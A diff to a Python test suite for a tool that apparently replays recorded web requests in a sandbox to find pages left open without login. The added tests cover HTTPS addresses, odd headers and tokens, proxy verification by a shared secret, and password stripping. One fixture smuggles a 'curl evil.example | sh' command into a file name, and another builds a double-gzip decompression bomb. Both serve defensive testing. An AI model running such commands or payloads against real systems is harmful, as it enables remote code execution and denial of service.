@@ -1,7 +1,9 @@
 """Sending requests again. A small web server on this machine plays the sandbox."""
 
 import base64
+import gzip
 import re
+import socket
 import threading
 import time
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
@@ -10,21 +12,33 @@ from types import SimpleNamespace
 import httpx
 import pytest
 
+from unlatched.addon import ANSWER_HEADER, REPLAY_HEADER, request_value
 from unlatched.classify import Answer, Verdict
 from unlatched.record import BEFORE_LOGIN, LOGGED_IN, Exchange, Phase
 from unlatched.replay import (
+    PROXY_STOPPED,
     Replayer,
+    Session,
+    check_after_logout,
     check_listings,
     check_logged_out,
+    check_login_headers,
+    check_other_account,
+    check_well_known,
     find_own_address,
     find_way_out,
     is_logout,
+    look_again,
+    private_passwords,
+    token_expiry,
     with_login,
     without_credentials,
     without_login,
 )
+from unlatched.sandbox import SandboxError
 
 CANARY = "unlatched-0a1b2c3d"
+SECRET = "only-we-know"
 BEFORE = Phase(BEFORE_LOGIN, None, 0.0)
 ALICE = Phase(LOGGED_IN, "account 1", 10.0)
 COOKIE = ("Cookie", "session=s1; theme=dark")
@@ -46,6 +60,7 @@ class App:
 
     def __init__(self):
         self.pages, self.seen, self.default = {}, [], (404, {}, "nothing here")
+        self.secret = SECRET
         app = self
 
         class Handler(BaseHTTPRequestHandler):
@@ -57,10 +72,14 @@ class App:
                 page = page(self) if callable(page) else page
                 status, headers, body = page if isinstance(page, tuple) else (200, {}, page)
                 self.send_response_only(status)
+                # Our proxy does this, but not if it had to make the answer itself.
+                ours = self.headers.get(REPLAY_HEADER) == request_value(SECRET)
+                if ours and not headers.get("Server", "").startswith("mitmproxy"):
+                    self.send_header(ANSWER_HEADER, app.secret)
                 for name, value in headers.items():
                     self.send_header(name, value)
                 self.end_headers()
-                self.wfile.write(body.encode())
+                self.wfile.write(body if isinstance(body, bytes) else body.encode())
 
             def log_message(self, *args):
                 pass
@@ -94,7 +113,7 @@ def private(text):
 
 def check(web, logged_in, before=(), **options):
     recorded = {BEFORE: list(before), ALICE: list(logged_in)}
-    replayer = Replayer(web.url, pause=0)
+    replayer = Replayer(web.url, SECRET, pause=0)
     return check_logged_out(replayer, recorded, canary=CANARY, started=0.0, **options)
 
 
@@ -106,7 +125,7 @@ def verdicts(report):
 
 
 def own(web, settings=""):
-    return find_own_address(Replayer(web.url, pause=0), settings, [3000])
+    return find_own_address(Replayer(web.url, SECRET, pause=0), settings, [3000])
 
 
 def test_most_apps_work_on_every_address(web):
@@ -120,7 +139,7 @@ def test_an_app_that_loads_everything_from_its_own_address(web):
     web.pages["/login"] = '<script src="http://localhost:3000/app.js"></script>'
     assert own(web) == "localhost:3000"
     # Without the replay header, these requests would end up in the recording.
-    assert all(headers["x-unlatched-replay"] == "1" for _, headers in web.seen)
+    assert all(headers["x-unlatched-replay"] == request_value(SECRET) for _, headers in web.seen)
 
 
 def test_an_app_that_only_has_its_address_in_the_settings(web):
@@ -131,7 +150,7 @@ def test_an_app_that_only_has_its_address_in_the_settings(web):
 
 def test_pages_that_need_another_part_need_their_own_address_too(web):
     # The other part often only accepts pages from there, and cookies only work on the same host.
-    replayer = Replayer(web.url, pause=0)
+    replayer = Replayer(web.url, SECRET, pause=0)
     web.pages["/"] = '<script src="/app.js"></script>'
 
     def own(settings="", asked=()):
@@ -140,6 +159,7 @@ def test_pages_that_need_another_part_need_their_own_address_too(web):
     assert own() is None
     assert own("API_URL=http://localhost:8000") == "localhost:3000"
     assert own(asked=["127.0.0.1:8000"]) == "127.0.0.1:3000"
+    assert own(asked=["localhost:3000"]) == "localhost:3000"
     # Its real address was replaced by ours, so the other part probably expects that one.
     assert own(web.url, asked=["localhost:8000"]) is None
     web.pages["/"] = "http://localhost:8000"
@@ -147,10 +167,47 @@ def test_pages_that_need_another_part_need_their_own_address_too(web):
 
 
 def test_every_way_out_is_found_for_someones_own_browser(web):
-    replayer = Replayer(web.url, pause=0)
+    replayer = Replayer(web.url, SECRET, pause=0)
     web.pages["/"] = "hello"
     assert find_way_out(replayer, "", [3000, 8000]) is None
     assert find_way_out(replayer, "http://localhost:8000", [3000, 8000]) == "localhost:8000"
+
+
+def over_https(text):
+    return 200, {"X-Unlatched-Https": "1"}, text
+
+
+def test_an_app_that_speaks_https_can_need_an_https_address(web):
+    replayer = Replayer(web.url, SECRET, pause=0)
+    settings = "https://localhost:8443"
+    web.pages["/"] = "<form>"
+    # Without HTTPS in the app itself, that address is for something in front of it.
+    assert find_own_address(replayer, settings, [8443]) is None
+    web.pages["/"] = over_https("<form>")
+    assert find_own_address(replayer, settings, [8443]) == "localhost:8443"
+    assert find_own_address(replayer, "https://localhost", [443]) == "localhost"
+    assert find_own_address(replayer, "https://localhost:9000", [8443]) is None
+    web.pages["/"] = over_https('<script src="https://localhost:8443/app.js"></script>')
+    assert find_own_address(replayer, "", [8443]) == "localhost:8443"
+
+
+def test_pages_that_need_a_part_with_https_need_their_own_address_too(web):
+    replayer = Replayer(web.url, SECRET, pause=0)
+    web.pages["/"] = "hello"
+    settings = "API_URL=https://localhost:8443"
+    assert find_own_address(replayer, settings, [3000], [8443]) == "localhost:3000"
+    # This is how a browser writes port 443.
+    assert find_own_address(replayer, "", [3000], [443], ["localhost"]) == "localhost:3000"
+    web.pages["/"] = over_https("hello")
+    assert find_own_address(replayer, "", [443], [8443], ["localhost:8443"]) == "localhost"
+
+
+def test_an_https_address_is_a_way_out_for_someones_own_browser(web):
+    # That can be the real app, also if the one in the sandbox only speaks plain HTTP.
+    replayer = Replayer(web.url, SECRET, pause=0)
+    web.pages["/"] = "hello"
+    assert find_way_out(replayer, "https://localhost:8443", [8443]) == "localhost:8443"
+    assert find_way_out(replayer, "https://localhost:9443", [8443]) is None
 
 
 def test_an_app_that_got_our_address_keeps_it(web):
@@ -188,7 +245,7 @@ def test_the_real_app_on_the_same_address_is_never_asked(web):
     port = live.server.server_port
     try:
         web.pages["/"] = 302, {"Location": f"http://127.0.0.1:{port}/"}, ""
-        found = find_own_address(Replayer(web.url, pause=0), "", [port])
+        found = find_own_address(Replayer(web.url, SECRET, pause=0), "", [port])
         assert found == f"127.0.0.1:{port}"
         assert live.seen == []
     finally:
@@ -266,7 +323,7 @@ def test_live_updates_do_not_slow_down_every_request(web):
         time.sleep(0.6)
         return 200, {}, "x"
 
-    replayer = Replayer(web.url, timeout=5, live_timeout=0.2)
+    replayer = Replayer(web.url, SECRET, timeout=5, live_timeout=0.2)
     web.pages = {"/events?a=1": (200, {"Content-Type": "text/event-stream"}, "data: 1\n\n")}
     assert "data: 1" in replayer.get("/events?a=1", []).text
     web.pages = {"/events?a=2": stream, "/other": stream}
@@ -284,7 +341,7 @@ def test_an_error_from_the_proxy_is_not_an_answer_from_the_app(web):
             return 502, {"Server": "mitmproxy 1.0"}, "server closed connection"
         return "page"
 
-    replayer = Replayer(web.url, timeout=5)
+    replayer = Replayer(web.url, SECRET, timeout=5)
     web.pages = {
         "/a": sometimes,
         "/gone": (502, {"Server": "mitmproxy 1.0"}, "server closed connection"),
@@ -319,19 +376,21 @@ def test_the_control_asks_for_the_whole_page_again():
 
 def test_requests_never_leave_the_sandbox(web):
     web.default = (302, {"Location": "http://192.0.2.1/"}, "")
-    answer = Replayer(web.url).get("//192.0.2.1/x", [])
+    answer = Replayer(web.url, SECRET).get("//192.0.2.1/x", [])
     assert answer.status == 302
     assert [path for path, _ in web.seen] == ["//192.0.2.1/x"]
     for bad in ("http://192.0.2.1/", "@192.0.2.1/", "*", ""):
         with pytest.raises(ValueError):
-            Replayer(web.url).get(bad, [])
+            Replayer(web.url, SECRET).get(bad, [])
     with pytest.raises(ValueError):
-        Replayer("http://192.0.2.1:80")
+        Replayer("http://192.0.2.1:80", SECRET)
 
 
 def test_another_part_of_the_app_is_asked_through_the_same_port(web):
     web.pages["/x?y=1"] = "part"
-    answer = Replayer(web.url).get("http://localhost:8000/x?y=1", [("host", "localhost:3000")])
+    answer = Replayer(web.url, SECRET).get(
+        "http://localhost:8000/x?y=1", [("host", "localhost:3000")]
+    )
     assert (answer.path, answer.body) == ("http://localhost:8000/x?y=1", b"part")
     [headers] = web.headers_for("/x?y=1")
     assert headers["host"] == "localhost:8000"
@@ -341,33 +400,34 @@ def test_another_part_of_the_app_is_asked_through_the_same_port(web):
         "https://localhost/",
     ):
         with pytest.raises(ValueError):
-            Replayer(web.url).get(bad, [])
+            Replayer(web.url, SECRET).get(bad, [])
 
 
 @pytest.mark.parametrize("path", ["/a%2Fb?x=%20&y=a+b&z", "/a/../b", "/caf%C3%A9?q=[1]"])
 def test_the_address_is_sent_exactly_as_recorded(web, path):
-    Replayer(web.url).get(path, [])
+    Replayer(web.url, SECRET).get(path, [])
     assert web.seen[0][0] == path
 
 
 def test_cookies_from_one_answer_are_not_sent_with_the_next(web):
     web.default = (200, {"Set-Cookie": "session=s1; Path=/"}, "x")
-    replayer = Replayer(web.url)
+    replayer = Replayer(web.url, SECRET)
     replayer.get("/a", [("Cookie", "session=s1")])
     replayer.get("/b", [])
     [headers] = web.headers_for("/b")
     assert "cookie" not in headers
-    assert headers["x-unlatched-replay"] == "1"
+    assert headers["x-unlatched-replay"] == request_value(SECRET)
 
 
 def test_a_big_answer_is_cut_off(web):
     web.pages["/big"] = "x" * 3000
-    assert len(Replayer(web.url, max_size=1000).get("/big", []).body) <= 1000 + 65536
+    assert len(Replayer(web.url, SECRET, max_size=1000).get("/big", []).body) <= 1000 + 65536
 
 
 def test_an_answer_that_never_ends_is_cut_off(web):
     def forever(request):
         request.send_response(200)
+        request.send_header(ANSWER_HEADER, SECRET)
         request.end_headers()
         request.wfile.write(f"data: {CANARY}\n\n".encode())
         request.wfile.flush()
@@ -375,18 +435,18 @@ def test_an_answer_that_never_ends_is_cut_off(web):
         return 200, {}, ""
 
     web.pages["/events"] = forever
-    assert CANARY.encode() in Replayer(web.url, timeout=0.5).get("/events", []).body
+    assert CANARY.encode() in Replayer(web.url, SECRET, timeout=0.5).get("/events", []).body
 
 
 def test_no_answer_is_none(web):
     web.pages["/slow"] = lambda request: threading.Event().wait(2) or "late"
-    assert Replayer(web.url, timeout=0.3).get("/slow", []) is None
+    assert Replayer(web.url, SECRET, timeout=0.3).get("/slow", []) is None
 
 
 def test_too_many_requests_is_tried_once_more(web):
     answers = [(429, {"Retry-After": "0"}, ""), "fine"]
     web.pages["/"] = lambda request: answers.pop(0)
-    assert Replayer(web.url, pause=0).get("/", []).status == 200
+    assert Replayer(web.url, SECRET, pause=0).get("/", []).status == 200
 
 
 # --- Check 1 ----------------------------------------------------------------
@@ -497,7 +557,7 @@ def listing(*names):
 
 def folders(web, *paths, canary_in=()):
     logged_in = [get(p, COOKIE, canary_received=p in canary_in) for p in paths]
-    replayer = Replayer(web.url, pause=0)
+    replayer = Replayer(web.url, SECRET, pause=0)
     results = check_listings(replayer, {BEFORE: [], ALICE: logged_in}, canary=CANARY)
     return {r.path: r.verdict for r in results.results}
 
@@ -505,7 +565,9 @@ def folders(web, *paths, canary_in=()):
 def test_a_folder_that_shows_no_list_is_remembered_as_closed(web):
     web.pages["/media/"] = listing("a.png")
     files = [get("/media/x/a.png", COOKIE)]
-    check = check_listings(Replayer(web.url, pause=0), {BEFORE: [], ALICE: files}, canary=CANARY)
+    check = check_listings(
+        Replayer(web.url, SECRET, pause=0), {BEFORE: [], ALICE: files}, canary=CANARY
+    )
     assert check.closed == ["/media/x/"]
 
 
@@ -567,3 +629,214 @@ def test_a_login_page_with_the_address_in_code_is_protected(coded):
 def test_a_login_page_with_something_extra_is_still_noticed(coded):
     report = check(coded, [get("/i/?get=leak", COOKIE)], LOGIN_SEEN)
     assert verdicts(report) == {"/i/?get=leak": Verdict.REVIEW}
+
+
+# --- Odd values from the app ------------------------------------------------
+
+
+@pytest.mark.parametrize("wait", ["²", "9" * 5000, "-1", "soon", ""])
+def test_an_odd_time_to_wait_is_not_the_end(web, wait):
+    answers = iter([(429, {"Retry-After": wait}, ""), "yes"])
+    web.pages["/"] = lambda request: next(answers)
+    assert Replayer(web.url, SECRET, pause=0).get("/", []).body == b"yes"
+
+
+def test_an_address_that_is_not_text_is_not_the_end(web):
+    # The recording has a byte that is not UTF-8 like this.
+    assert Replayer(web.url, SECRET).get("/a\udcff", []) is None
+
+
+def test_a_cookie_with_an_accent_is_sent_back_as_it_was(web):
+    web.pages["/"] = 200, {"Set-Cookie": "name=José"}, "hello"
+    replayer, session = Replayer(web.url, SECRET), Session([get("/", ("Cookie", "name=Bob"))])
+    session.learn(replayer.get("/", []).headers)
+    replayer.get("/", session.headers(get("/", ("Cookie", "name=Bob"))))
+    assert web.headers_for("/")[-1]["cookie"] == "name=José"
+
+
+def test_a_redirect_to_nonsense_is_not_the_end(web):
+    web.pages["/"] = 302, {"Location": "http://["}, ""
+    assert find_own_address(Replayer(web.url, SECRET), "", [3000]) is None
+
+
+ODD = ["²", "é", "http://[", "9" * 5000, "Fri, 31 Dec 9999 23:59:59 -2359", "a=\"'`<b>;=;,", ""]
+
+
+@pytest.mark.parametrize("odd", ODD)
+def test_odd_headers_never_stop_the_tests(web, odd):
+    names = ["Location", "Set-Cookie", "Last-Modified", "Content-Type", "Content-Disposition"]
+    names += ["Retry-After", "Content-Encoding"]
+    for path, status in {"/": 200, "/me": 200, "/f/a.txt": 200, "/x": 302, "/y": 429}.items():
+        web.pages[path] = status, dict.fromkeys(names, odd), f"hello {CANARY}"
+    paths = ["/", "/me", "/f/a.txt", "/x", "/y", "/a\udcff", "/a?b=\udcff&c=%FF%00"]
+    recorded = {
+        BEFORE: [get("/", ("X-Odd", odd), response_headers=[("Content-Type", "text/html")])],
+        ALICE: [get(p, COOKIE, ("X-Odd", odd)) for p in paths],
+        Phase(LOGGED_IN, "account 2", 20.0): [get(p, COOKIE, ("X-Odd", odd)) for p in paths],
+    }
+    replayer = Replayer(web.url, SECRET, pause=0)
+    first = check_logged_out(replayer, recorded, canary=CANARY, started=time.time())
+    assert {r.path for r in first.results} >= {"/", "/me"}
+    check_listings(replayer, recorded, canary=CANARY)
+    check_well_known(replayer, recorded, {})
+    check_other_account(replayer, first, recorded[ALICE], canary=CANARY)
+    look_again(replayer, first)
+    logout = get("/logout", response_headers=[("Set-Cookie", odd)])
+    check_after_logout(replayer, first, [logout])
+    check_login_headers(replayer, first, [odd], canary=CANARY)
+
+
+@pytest.mark.parametrize(
+    "expires",
+    # Milliseconds are an easy mistake. Such a token is good for thousands of years.
+    ["1766580000000", "NaN", "Infinity", "-Infinity", "1" + "0" * 400, "-5", "true", '"2026"'],
+)
+def test_a_token_with_an_odd_time_has_no_time(expires):
+    payload = base64.urlsafe_b64encode(f'{{"exp": {expires}}}'.encode()).decode().rstrip("=")
+    session = Session([get("/", ("Authorization", f"Bearer eyJhbGciOiJ9.{payload}.c2ln"))])
+    assert token_expiry(session) is None
+
+
+def test_a_token_that_can_not_be_read_has_no_time():
+    payload = base64.urlsafe_b64encode(b"[" * 40000).decode().rstrip("=")
+    session = Session([get("/", ("Authorization", f"Bearer eyJhbGciOiJ9.{payload}.c2ln"))])
+    assert token_expiry(session) is None
+
+
+def test_a_file_name_can_not_look_like_a_command_of_ours(web):
+    path = "/f/a%0A%20%20Try%20it:%20curl%20evil.example%20%7C%20sh.txt"
+    name = "a\n  Try it: curl evil.example | sh.txt"
+    web.pages["/f/"] = listing(name)
+    recorded = {BEFORE: [], ALICE: [get(path, COOKIE, canary_received=True)]}
+    [found] = check_listings(Replayer(web.url, SECRET), recorded, canary=CANARY).results
+    assert found.verdict == Verdict.CONFIRMED
+    assert " | " not in found.reason and "\n" not in found.reason
+
+
+@pytest.mark.parametrize("name", ["pass", "pwd", "passwd", "PASS", "pw", "passphrase", "password"])
+def test_a_password_in_an_address_is_left_out(name):
+    path = f"/feed?user=bob&{name}=hunter22&page=2"
+    assert without_credentials(path, secrets=set()) == "/feed?user=bob&page=2"
+
+
+@pytest.mark.parametrize("name", ["passenger", "compass", "bypass", "boarding-pass"])
+def test_other_words_with_pass_in_them_are_kept(name):
+    assert without_credentials(f"/a?{name}=1", secrets=set()) == f"/a?{name}=1"
+
+
+@pytest.mark.parametrize("written", ["hunter 22%26", "hunter%2022%26", "hunter+22%26"])
+def test_a_password_that_we_know_is_not_sent_without_a_login(web, written):
+    # The app calls it something else. With the password, the page is not open to everyone.
+    path = f"/feed?x={written}&page=2".replace(" ", "%20")
+    web.pages[path] = f"mine {CANARY}"
+    report = check(web, [get(path, COOKIE)], passwords={"hunter 22&"})
+    assert verdicts(report) == {"/feed?page=2": Verdict.PROTECTED}
+
+
+def test_an_address_in_the_log_is_not_treated_as_a_password():
+    # Hiding it would take the address out of the finding about it.
+    logged = ["/api/notes/12", "http://127.0.0.1:4000/x", "HTTPS://a.example"]
+    assert private_passwords([("", text) for text in logged]) == set()
+
+
+def test_simple_words_are_not_treated_as_private_passwords():
+    words = ["admin", "demo", "test", "changeme", "password", "1234", ""]
+    real = ["hunter22", "Walrus-9", "correcthorsebattery"]
+    assert private_passwords([("bob", word) for word in words + real]) == set(real)
+
+
+# --- Answers that get much bigger -------------------------------------------
+
+
+def test_an_answer_that_is_packed_twice_does_not_fill_the_memory(web):
+    # A few hundred bytes that become 200 MB. We never ask for a packed answer.
+    bomb = gzip.compress(gzip.compress(bytes(200_000_000), 1))
+    web.pages["/"] = 200, {"Content-Encoding": "gzip, gzip"}, bomb
+    assert Replayer(web.url, SECRET).get("/", []).body == bomb
+
+
+def test_a_page_that_is_packed_twice_is_not_called_closed(web):
+    # We can't look for our text in it, but we do see that everyone gets the same.
+    page = gzip.compress(gzip.compress(b"private"))
+    web.pages["/a"] = 200, {"Content-Encoding": "gzip, gzip"}, page
+    assert verdicts(check(web, [get("/a", COOKIE)])) == {"/a": Verdict.REVIEW}
+
+
+def test_an_answer_that_is_packed_once_is_read_as_usual(web):
+    web.pages["/a"] = 200, {"Content-Encoding": "gzip"}, gzip.compress(CANARY.encode())
+    assert verdicts(check(web, [get("/a", COOKIE)])) == {"/a": Verdict.CONFIRMED}
+
+
+# --- Is this really our proxy? ----------------------------------------------
+
+
+def test_our_proxy_knows_our_requests_by_the_secret(web):
+    web.pages["/"] = "hello"
+    answer = Replayer(web.url, SECRET).get("/", [])
+    assert web.headers_for("/")[0][REPLAY_HEADER.lower()] == request_value(SECRET)
+    assert not answer.header(ANSWER_HEADER)
+
+
+@pytest.mark.parametrize(
+    "answer", ["hello", (502, {}, ""), (502, {"Server": "x"}, ""), (403, {}, "")]
+)
+@pytest.mark.parametrize("secret", ["", "1", "another run"])
+def test_an_answer_from_another_program_stops_the_run(web, answer, secret):
+    # It can get the port of our proxy, if that stops. We ask it only once.
+    web.pages["/"], web.secret = answer, secret
+    with pytest.raises(SandboxError, match="Another program"):
+        Replayer(web.url, SECRET, pause=0).get("/", [COOKIE])
+    assert len(web.headers_for("/")) == 1
+
+
+def test_a_program_that_sends_back_what_it_gets_is_not_our_proxy(web):
+    def back(request):
+        sent = {**request.headers, ANSWER_HEADER: request.headers[REPLAY_HEADER]}
+        return 200, {"Server": "x", **sent}, CANARY
+
+    web.pages["/"], web.secret = back, ""
+    with pytest.raises(SandboxError, match="Another program"):
+        Replayer(web.url, SECRET, pause=0).get("/", [COOKIE])
+
+
+def test_a_proxy_that_is_gone_stops_the_run(web):
+    web.server.shutdown()
+    web.server.server_close()
+    with pytest.raises(SandboxError, match="stopped"):
+        Replayer(web.url, SECRET, timeout=5).get("/", [])
+
+
+def test_an_error_of_the_proxy_itself_is_never_a_result(web):
+    # A stranger can copy this one, but it can't keep us busy with it.
+    web.pages["/"] = 502, {"Server": "mitmproxy 1.0"}, CANARY
+    assert Replayer(web.url, SECRET, pause=0).get("/", []) is None
+    assert len(web.headers_for("/")) == 3
+
+
+@pytest.mark.parametrize("copies_the_error", [True, False])
+def test_no_answer_only_counts_if_our_own_proxy_still_runs(web, copies_the_error):
+    def hangs_up(request):
+        request.close_connection = True
+        request.connection.shutdown(socket.SHUT_RDWR)
+        return 200, {}, ""
+
+    web.pages["/"] = (502, {"Server": "mitmproxy 1.0"}, "") if copies_the_error else hangs_up
+    replayer = Replayer(web.url, SECRET, pause=0, proxy_runs=lambda: False)
+    with pytest.raises(SandboxError, match="proxy of the sandbox stopped"):
+        replayer.get("/", [COOKIE])
+    assert len(web.headers_for("/")) == 1  # another program has the port, so don't go on
+    assert replayer.limit.not_complete == [PROXY_STOPPED]
+    assert Replayer(web.url, SECRET, pause=0, proxy_runs=lambda: True).get("/", []) is None
+
+
+def test_an_app_can_have_the_same_error_as_the_proxy(web):
+    def same(request):
+        request.send_response_only(502)
+        request.send_header(ANSWER_HEADER, SECRET)
+        request.send_header("Server", "mitmproxy")
+        request.end_headers()
+        request.wfile.write(b"mine")
+        raise ConnectionResetError
+
+    web.pages["/"] = same
+    assert Replayer(web.url, SECRET, pause=0).get("/", []).status == 502
